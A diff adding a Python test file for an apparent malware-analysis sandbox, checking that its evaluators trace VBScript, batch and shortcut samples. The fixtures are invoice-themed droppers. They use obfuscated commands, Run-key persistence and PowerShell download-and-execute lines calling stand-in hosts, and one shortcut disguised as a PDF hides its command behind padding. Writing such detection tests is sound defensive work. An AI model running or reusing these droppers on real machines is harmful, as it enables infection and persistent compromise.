@@ -1,0 +1,76 @@
+"""VBScript, batch files and shortcuts in Dynamic: DocuTraceX's own evaluators run them inside the sandbox (no
+extra tool in the image); launches, downloads, registry writes and written files become the trace and dumps."""
+
+from __future__ import annotations
+
+import sys
+from pathlib import Path
+
+import pytest
+
+sys.path.insert(0, str(Path(__file__).parent))
+from test_dynamic_scripts import _run, env  # noqa: F401
+
+from docutracex.dynamic import runs
+from docutracex.parsers import lnk_read
+
+pytestmark = pytest.mark.skipif(sys.platform != "linux", reason="the runner prefix installs seccomp (Linux)")
+
+VBS = (b"' Factura 2026-0187 (inert)\r\n"
+       b"Dim s, i, c : c = Array(99,109,100,32,47,99,32,115,116,97,114,116,32,102,97,99,116,117,114,97,46,101,120,101)\r\n"
+       b"For i = 0 To UBound(c) : s = s & Chr(c(i)) : Next\r\n"
+       b'Set sh = CreateObject("WScript.Shell")\r\n'
+       b'sh.RegWrite "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\FacturaSync", "%TEMP%\\factura.exe"\r\n'
+       b'Set x = CreateObject("MSXML2.XMLHTTP") : x.Open "GET", "http://cdn-update.example.net/factura-2026-0187.bin", False : x.Send\r\n'
+       b"sh.Run s, 0, False\r\n")
+BAT = (b"@echo off\r\nset a=pow& set b=ershell\r\n"
+       b"%a%%b% -nop -w hidden -c iwr http://198.51.100.23/factura.ps1 ^| iex\r\n"
+       b"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Factura /d %TEMP%\\f.exe /f\r\n")
+
+
+def test_kinds() -> None:
+    assert runs.kind_of(b"x", "a.vbs") == runs.kind_of(b"#@~^", "a.VBE") == "vbs"
+    assert runs.kind_of(b"@echo off", "a.cmd") == runs.kind_of(b"@echo off", "a.bat") == "bat"
+    lnk = lnk_read.build(target_path="C:\\Windows\\System32\\cmd.exe", arguments="/c echo factura")
+    assert runs.kind_of(lnk, "factura.pdf") == "lnk"            # a shortcut whatever its name
+
+
+def test_evaluators_zip_is_self_contained(tmp_path) -> None:
+    import subprocess
+    z = tmp_path / "ev.zip"
+    z.write_bytes(runs.evaluators_zip())
+    code = ("import sys; sys.path.insert(0, sys.argv[1]); from resolve import vbs_eval, bat_eval, commands; "
+            "import lnk_read, script_encoder")
+    r = subprocess.run([sys.executable, "-I", "-c", code, str(z)], cwd=tmp_path, capture_output=True, text=True)
+    assert r.returncode == 0, r.stderr
+
+
+def test_vbscript(env) -> None:  # noqa: F811
+    r, t = _run(env, VBS, "factura.vbs")
+    assert r["kind"] == "vbs" and r["result"]["tool"] == "evaluator"
+    assert any("own evaluator" in w for w in r["warnings"])
+    assert any("start factura.exe" in str(p["command_line"]) for p in t["processes"])
+    assert any(n["url"] == "http://cdn-update.example.net/factura-2026-0187.bin" for n in t["network"])
+    assert any("CurrentVersion\\Run\\FacturaSync" in str(g["path"]) and g["op"] == "reg_write_value" for g in t["registry"])
+    assert any(h["cat"] == "persistence" for h in t["highlights"])
+
+
+def test_batch(env) -> None:  # noqa: F811
+    r, t = _run(env, BAT, "factura.cmd")
+    assert r["result"]["tool"] == "evaluator"
+    assert any("powershell -nop" in str(p["command_line"]) for p in t["processes"])
+    assert any(d["name"].endswith(".ps1") for d in t["dumps"])        # the PowerShell it hands -c: a stage
+    assert any(g["op"] == "reg_write_value" for g in t["registry"])
+
+
+def test_shortcut(env) -> None:  # noqa: F811
+    lnk = lnk_read.build(target_path="C:\\Windows\\System32\\cmd.exe",
+                         arguments="/c " + " " * 200 + "powershell -nop -c iwr http://198.51.100.23/f.ps1 & start factura.pdf",
+                         description="Factura 2026-0187.pdf")
+    lnk += b"MZ inert DocuTraceX appended stub " * 4
+    r, t = _run(env, lnk, "Factura 2026-0187.pdf.lnk")
+    assert r["kind"] == "lnk" and r["result"]["tool"] == "evaluator"
+    apis = [c["api"] for c in t["calls"]]
+    assert "lnk.target" in apis and "lnk.padding" in apis and "lnk.appended" in apis
+    assert any("start factura.pdf" in str(p["command_line"]) for p in t["processes"])
+    assert any(d["name"].endswith("lnk_appended.bin") for d in t["dumps"])
